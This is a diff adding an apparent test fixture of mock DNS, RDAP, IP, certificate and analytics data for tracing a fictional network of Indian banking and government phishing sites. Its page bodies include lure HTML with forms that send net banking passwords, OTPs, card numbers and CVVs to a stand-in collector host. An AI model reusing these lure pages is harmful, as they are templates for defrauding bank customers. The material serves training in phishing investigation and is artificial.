@@ -1,0 +1,666 @@
+{
+ "redirects": {
+  "https://bit.ly/sbi-kyc-24": "https://sbi-kyc-update.online/r?id=8812",
+  "https://sbi-kyc-update.online/r?id=8812": "https://secure.sbi-kyc-update.online/verify"
+ },
+ "pages": {
+  "https://secure.sbi-kyc-update.online/verify": {
+   "body": "<!doctype html><html><head><meta charset=\"utf-8\"><title>SBI YONO – KYC Update Required</title>\n<link rel=\"icon\" href=\"/assets/fav.ico\">\n<script async src=\"https://www.googletagmanager.com/gtag/js?id=G-7KQX2M9PLD\"></script>\n<script>gtag('config','G-7KQX2M9PLD');</script></head><body>\n<h2>Dear Customer, your YONO SBI account will be BLOCKED within 24 hours</h2>\n<p>आपका खाता बंद कर दिया जाएगा। तुरंत KYC update करें. Your PAN card is not linked.</p>\n<form method=\"post\" action=\"https://api-collect.panelhub.xyz/submit.php\">\n <input name=\"uid\" placeholder=\"User ID\"><input type=\"password\" name=\"pwd\" placeholder=\"Net Banking Password\">\n <input name=\"otp\" placeholder=\"Enter OTP\"><input name=\"dc\" placeholder=\"Debit Card Number\"><input name=\"cvv\" placeholder=\"CVV\">\n <button>Verify Now</button></form>\n<p>Pay ₹10 verification fee via UPI: <b>sbi.kyc.refund@ybl</b></p>\n<p>Help desk: <a href=\"https://wa.me/919876543210\">WhatsApp</a> | <a href=\"https://t.me/sbi_kyc_helpdesk\">Telegram</a></p>\n</body></html>"
+  },
+  "https://api-collect.panelhub.xyz/submit.php": {
+   "body": "{\"status\":\"ok\",\"bot\":\"tg-forward\"}"
+  },
+  "https://hdfc-reward-points.top/": {
+   "body": "<!doctype html><html><head><meta charset=\"utf-8\"><title>HDFC Reward Points – Redeem Today</title>\n<link rel=\"icon\" href=\"/assets/fav.ico\">\n<script async src=\"https://www.googletagmanager.com/gtag/js?id=G-7KQX2M9PLD\"></script>\n<script>gtag('config','G-7KQX2M9PLD');</script></head><body>\n<h2>Congratulations! 7,850 HDFC reward points expire today</h2>\n<p>Redeem immediately. Pay ₹49 processing charge to rewards.hdfc.redeem@ybl</p>\n<p>Call us: +91 87654 32109 or WhatsApp <a href=\"https://wa.me/919876543210\">here</a></p>\n<form action=\"https://api-collect.panelhub.xyz/submit.php\"><input name=\"dc\" placeholder=\"Debit Card Number\"><input name=\"otp\" placeholder=\"OTP\"></form>\n</body></html>"
+  },
+  "https://icici-kyc-verify.shop/": {
+   "body": "<!doctype html><html><head><meta charset=\"utf-8\"><title>ICICI iMobile – KYC Pending</title>\n<link rel=\"icon\" href=\"/assets/fav.ico\">\n<script async src=\"https://www.googletagmanager.com/gtag/js?id=G-7KQX2M9PLD\"></script>\n<script>gtag('config','G-7KQX2M9PLD');</script></head><body>\n<h2>ICICI KYC verification pending – account suspended</h2>\n<p>Pay ₹10 to sbi.kyc.refund@ybl to reactivate. Support: <a href=\"https://t.me/sbi_kyc_helpdesk\">t.me/sbi_kyc_helpdesk</a></p>\n<form action=\"/v.php\"><input name=\"otp\" placeholder=\"OTP\"><input type=\"password\" name=\"mpin\" placeholder=\"MPIN\"></form>\n</body></html>"
+  },
+  "https://indiapost-redelivery.online/": {
+   "body": "<!doctype html><html><head><meta charset=\"utf-8\"><title>India Post – Parcel on Hold</title>\n<link rel=\"icon\" href=\"/assets/fav.ico\">\n<script async src=\"https://www.googletagmanager.com/gtag/js?id=G-7KQX2M9PLD\"></script>\n<script>gtag('config','G-7KQX2M9PLD');</script></head><body>\n<h2>Your parcel is held at the warehouse due to incomplete address</h2>\n<p>Pay ₹25 redelivery fee within 24 hours: indiapost.redeliver@axl</p>\n<p>Customer care: 8765432109</p>\n</body></html>"
+  },
+  "https://pmkisan-refund-status.xyz/": {
+   "body": "<!doctype html><html><head><meta charset=\"utf-8\"><title>PM-KISAN Refund Status</title>\n<link rel=\"icon\" href=\"/assets/fav.ico\">\n<script async src=\"https://www.googletagmanager.com/gtag/js?id=G-7KQX2M9PLD\"></script>\n<script>gtag('config','G-7KQX2M9PLD');</script></head><body>\n<h2>PM Kisan 17th installment refund pending</h2>\n<p>Enter Aadhaar number to receive ₹6000 refund. Processing fee to pmkisan.refund@paytm</p>\n<p>Helpline +91-7654321098 | Join <a href=\"https://t.me/pmkisan_refund_official\">Telegram</a></p>\n<p>USDT accepted: TQ5f3XyBvK1aLmN8pR2sT4uW6xY9zA7bCd</p>\n</body></html>"
+  },
+  "https://myrecipes-amma.com/": {
+   "body": "<!doctype html><html><head><title>Amma's Recipe Blog</title></head>\n<body><h1>Gongura pachadi</h1><p>A tangy Andhra classic.</p></body></html>"
+  },
+  "https://secure.sbi-kyc-update.online/assets/fav.ico": {
+   "b64": "AAABAAEAEBBTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWI="
+  },
+  "https://hdfc-reward-points.top/assets/fav.ico": {
+   "b64": "AAABAAEAEBBTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWI="
+  },
+  "https://icici-kyc-verify.shop/assets/fav.ico": {
+   "b64": "AAABAAEAEBBTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWI="
+  },
+  "https://indiapost-redelivery.online/assets/fav.ico": {
+   "b64": "AAABAAEAEBBTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWI="
+  },
+  "https://pmkisan-refund-status.xyz/assets/fav.ico": {
+   "b64": "AAABAAEAEBBTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWJTQkktS0lULXYzLjItcGFuZWxodWI="
+  }
+ },
+ "dns": {
+  "sbi-kyc-update.online": {
+   "A": [
+    "203.0.113.45"
+   ],
+   "NS": [
+    "ns1.fastdns-demo.top",
+    "ns2.fastdns-demo.top"
+   ]
+  },
+  "panelhub.xyz": {
+   "A": [
+    "203.0.113.77"
+   ],
+   "NS": [
+    "ns1.fastdns-demo.top"
+   ]
+  },
+  "hdfc-reward-points.top": {
+   "A": [
+    "203.0.113.45"
+   ],
+   "NS": [
+    "ns1.fastdns-demo.top"
+   ]
+  },
+  "icici-kyc-verify.shop": {
+   "A": [
+    "203.0.113.45"
+   ],
+   "NS": [
+    "ns1.fastdns-demo.top"
+   ]
+  },
+  "indiapost-redelivery.online": {
+   "A": [
+    "203.0.113.120"
+   ],
+   "NS": [
+    "ns1.fastdns-demo.top"
+   ]
+  },
+  "pmkisan-refund-status.xyz": {
+   "A": [
+    "203.0.113.120"
+   ]
+  },
+  "myrecipes-amma.com": {
+   "A": [
+    "203.0.113.45"
+   ]
+  },
+  "airtel-kyc-sim.site": {
+   "A": [
+    "203.0.113.120"
+   ]
+  },
+  "bit.ly": {
+   "A": [
+    "67.199.248.10"
+   ]
+  }
+ },
+ "rdap": {
+  "sbi-kyc-update.online": {
+   "events": [
+    {
+     "eventAction": "registration",
+     "eventDate": "@days_ago:9"
+    }
+   ],
+   "entities": [
+    {
+     "roles": [
+      "registrar"
+     ],
+     "vcardArray": [
+      "vcard",
+      [
+       [
+        "fn",
+        {},
+        "text",
+        "Demo Budget Registrar Ltd"
+       ]
+      ]
+     ],
+     "entities": [
+      {
+       "roles": [
+        "abuse"
+       ],
+       "vcardArray": [
+        "vcard",
+        [
+         [
+          "email",
+          {},
+          "text",
+          "abuse@demo-budget-registrar.example"
+         ]
+        ]
+       ]
+      }
+     ]
+    },
+    {
+     "roles": [
+      "registrant"
+     ],
+     "vcardArray": [
+      "vcard",
+      [
+       [
+        "fn",
+        {},
+        "text",
+        "REDACTED FOR PRIVACY"
+       ]
+      ]
+     ]
+    }
+   ]
+  },
+  "panelhub.xyz": {
+   "events": [
+    {
+     "eventAction": "registration",
+     "eventDate": "@days_ago:41"
+    }
+   ],
+   "entities": [
+    {
+     "roles": [
+      "registrar"
+     ],
+     "vcardArray": [
+      "vcard",
+      [
+       [
+        "fn",
+        {},
+        "text",
+        "Demo Offshore Names Inc"
+       ]
+      ]
+     ],
+     "entities": [
+      {
+       "roles": [
+        "abuse"
+       ],
+       "vcardArray": [
+        "vcard",
+        [
+         [
+          "email",
+          {},
+          "text",
+          "abuse@offshore-names.example"
+         ]
+        ]
+       ]
+      }
+     ]
+    },
+    {
+     "roles": [
+      "registrant"
+     ],
+     "vcardArray": [
+      "vcard",
+      [
+       [
+        "fn",
+        {},
+        "text",
+        "R. Kumar (fictional)"
+       ],
+       [
+        "email",
+        {},
+        "text",
+        "panelhub.admin@protonmail.example"
+       ]
+      ]
+     ]
+    }
+   ]
+  },
+  "hdfc-reward-points.top": {
+   "events": [
+    {
+     "eventAction": "registration",
+     "eventDate": "@days_ago:12"
+    }
+   ],
+   "entities": [
+    {
+     "roles": [
+      "registrar"
+     ],
+     "vcardArray": [
+      "vcard",
+      [
+       [
+        "fn",
+        {},
+        "text",
+        "Demo Budget Registrar Ltd"
+       ]
+      ]
+     ],
+     "entities": [
+      {
+       "roles": [
+        "abuse"
+       ],
+       "vcardArray": [
+        "vcard",
+        [
+         [
+          "email",
+          {},
+          "text",
+          "abuse@demo-budget-registrar.example"
+         ]
+        ]
+       ]
+      }
+     ]
+    },
+    {
+     "roles": [
+      "registrant"
+     ],
+     "vcardArray": [
+      "vcard",
+      [
+       [
+        "fn",
+        {},
+        "text",
+        "REDACTED FOR PRIVACY"
+       ]
+      ]
+     ]
+    }
+   ]
+  },
+  "icici-kyc-verify.shop": {
+   "events": [
+    {
+     "eventAction": "registration",
+     "eventDate": "@days_ago:6"
+    }
+   ],
+   "entities": [
+    {
+     "roles": [
+      "registrar"
+     ],
+     "vcardArray": [
+      "vcard",
+      [
+       [
+        "fn",
+        {},
+        "text",
+        "Demo Budget Registrar Ltd"
+       ]
+      ]
+     ],
+     "entities": [
+      {
+       "roles": [
+        "abuse"
+       ],
+       "vcardArray": [
+        "vcard",
+        [
+         [
+          "email",
+          {},
+          "text",
+          "abuse@demo-budget-registrar.example"
+         ]
+        ]
+       ]
+      }
+     ]
+    },
+    {
+     "roles": [
+      "registrant"
+     ],
+     "vcardArray": [
+      "vcard",
+      [
+       [
+        "fn",
+        {},
+        "text",
+        "REDACTED FOR PRIVACY"
+       ]
+      ]
+     ]
+    }
+   ]
+  },
+  "indiapost-redelivery.online": {
+   "events": [
+    {
+     "eventAction": "registration",
+     "eventDate": "@days_ago:22"
+    }
+   ],
+   "entities": [
+    {
+     "roles": [
+      "registrar"
+     ],
+     "vcardArray": [
+      "vcard",
+      [
+       [
+        "fn",
+        {},
+        "text",
+        "Demo Offshore Names Inc"
+       ]
+      ]
+     ],
+     "entities": [
+      {
+       "roles": [
+        "abuse"
+       ],
+       "vcardArray": [
+        "vcard",
+        [
+         [
+          "email",
+          {},
+          "text",
+          "abuse@offshore-names.example"
+         ]
+        ]
+       ]
+      }
+     ]
+    },
+    {
+     "roles": [
+      "registrant"
+     ],
+     "vcardArray": [
+      "vcard",
+      [
+       [
+        "fn",
+        {},
+        "text",
+        "REDACTED FOR PRIVACY"
+       ]
+      ]
+     ]
+    }
+   ]
+  },
+  "pmkisan-refund-status.xyz": {
+   "events": [
+    {
+     "eventAction": "registration",
+     "eventDate": "@days_ago:3"
+    }
+   ],
+   "entities": [
+    {
+     "roles": [
+      "registrar"
+     ],
+     "vcardArray": [
+      "vcard",
+      [
+       [
+        "fn",
+        {},
+        "text",
+        "Demo Offshore Names Inc"
+       ]
+      ]
+     ],
+     "entities": [
+      {
+       "roles": [
+        "abuse"
+       ],
+       "vcardArray": [
+        "vcard",
+        [
+         [
+          "email",
+          {},
+          "text",
+          "abuse@offshore-names.example"
+         ]
+        ]
+       ]
+      }
+     ]
+    },
+    {
+     "roles": [
+      "registrant"
+     ],
+     "vcardArray": [
+      "vcard",
+      [
+       [
+        "fn",
+        {},
+        "text",
+        "REDACTED FOR PRIVACY"
+       ]
+      ]
+     ]
+    }
+   ]
+  },
+  "airtel-kyc-sim.site": {
+   "events": [
+    {
+     "eventAction": "registration",
+     "eventDate": "@days_ago:15"
+    }
+   ],
+   "entities": [
+    {
+     "roles": [
+      "registrar"
+     ],
+     "vcardArray": [
+      "vcard",
+      [
+       [
+        "fn",
+        {},
+        "text",
+        "Demo Budget Registrar Ltd"
+       ]
+      ]
+     ],
+     "entities": [
+      {
+       "roles": [
+        "abuse"
+       ],
+       "vcardArray": [
+        "vcard",
+        [
+         [
+          "email",
+          {},
+          "text",
+          "abuse@demo-budget-registrar.example"
+         ]
+        ]
+       ]
+      }
+     ]
+    },
+    {
+     "roles": [
+      "registrant"
+     ],
+     "vcardArray": [
+      "vcard",
+      [
+       [
+        "fn",
+        {},
+        "text",
+        "REDACTED FOR PRIVACY"
+       ]
+      ]
+     ]
+    }
+   ]
+  },
+  "myrecipes-amma.com": {
+   "events": [
+    {
+     "eventAction": "registration",
+     "eventDate": "@days_ago:2400"
+    }
+   ],
+   "entities": [
+    {
+     "roles": [
+      "registrar"
+     ],
+     "vcardArray": [
+      "vcard",
+      [
+       [
+        "fn",
+        {},
+        "text",
+        "Demo Mainstream Registrar"
+       ]
+      ]
+     ],
+     "entities": [
+      {
+       "roles": [
+        "abuse"
+       ],
+       "vcardArray": [
+        "vcard",
+        [
+         [
+          "email",
+          {},
+          "text",
+          "abuse@mainstream.example"
+         ]
+        ]
+       ]
+      }
+     ]
+    },
+    {
+     "roles": [
+      "registrant"
+     ],
+     "vcardArray": [
+      "vcard",
+      [
+       [
+        "fn",
+        {},
+        "text",
+        "Lakshmi R"
+       ]
+      ]
+     ]
+    }
+   ]
+  }
+ },
+ "ipinfo": {
+  "203.0.113.45": {
+   "status": "success",
+   "country": "Netherlands",
+   "city": "Amsterdam",
+   "isp": "NightOwl Bulletproof VPS (demo)",
+   "org": "NightOwl",
+   "as": "AS64500 NIGHTOWL-DEMO",
+   "asname": "NIGHTOWL-DEMO",
+   "hosting": true,
+   "abuse": "abuse@nightowl-vps.example"
+  },
+  "203.0.113.77": {
+   "status": "success",
+   "country": "Russia",
+   "city": "Moscow",
+   "isp": "Frantech-like Bulletproof (demo)",
+   "org": "BPH",
+   "as": "AS64501 BPH-DEMO",
+   "asname": "BPH-DEMO",
+   "hosting": true,
+   "abuse": "abuse@bph.example"
+  },
+  "203.0.113.120": {
+   "status": "success",
+   "country": "Singapore",
+   "city": "Singapore",
+   "isp": "Vultr-like Cloud (demo)",
+   "org": "Cloud",
+   "as": "AS64502 CLOUD-DEMO",
+   "asname": "CLOUD-DEMO",
+   "hosting": true,
+   "abuse": "abuse@cloud-demo.example"
+  }
+ },
+ "reverse_ip": {
+  "203.0.113.45": [
+   "sbi-kyc-update.online",
+   "secure.sbi-kyc-update.online",
+   "hdfc-reward-points.top",
+   "icici-kyc-verify.shop",
+   "myrecipes-amma.com"
+  ],
+  "203.0.113.120": [
+   "indiapost-redelivery.online",
+   "pmkisan-refund-status.xyz",
+   "airtel-kyc-sim.site"
+  ]
+ },
+ "ct": {
+  "sbi-kyc-update.online": [
+   "secure.sbi-kyc-update.online",
+   "pay.sbi-kyc-update.online",
+   "verify.sbi-kyc-update.online",
+   "yono.sbi-kyc-update.online"
+  ]
+ },
+ "analytics": {
+  "G-7KQX2M9PLD": [
+   "sbi-kyc-update.online",
+   "indiapost-redelivery.online",
+   "pmkisan-refund-status.xyz"
+  ]
+ },
+ "favicon": {
+  "185248567": [
+   "hdfc-reward-points.top",
+   "icici-kyc-verify.shop",
+   "airtel-kyc-sim.site"
+  ]
+ }
+}
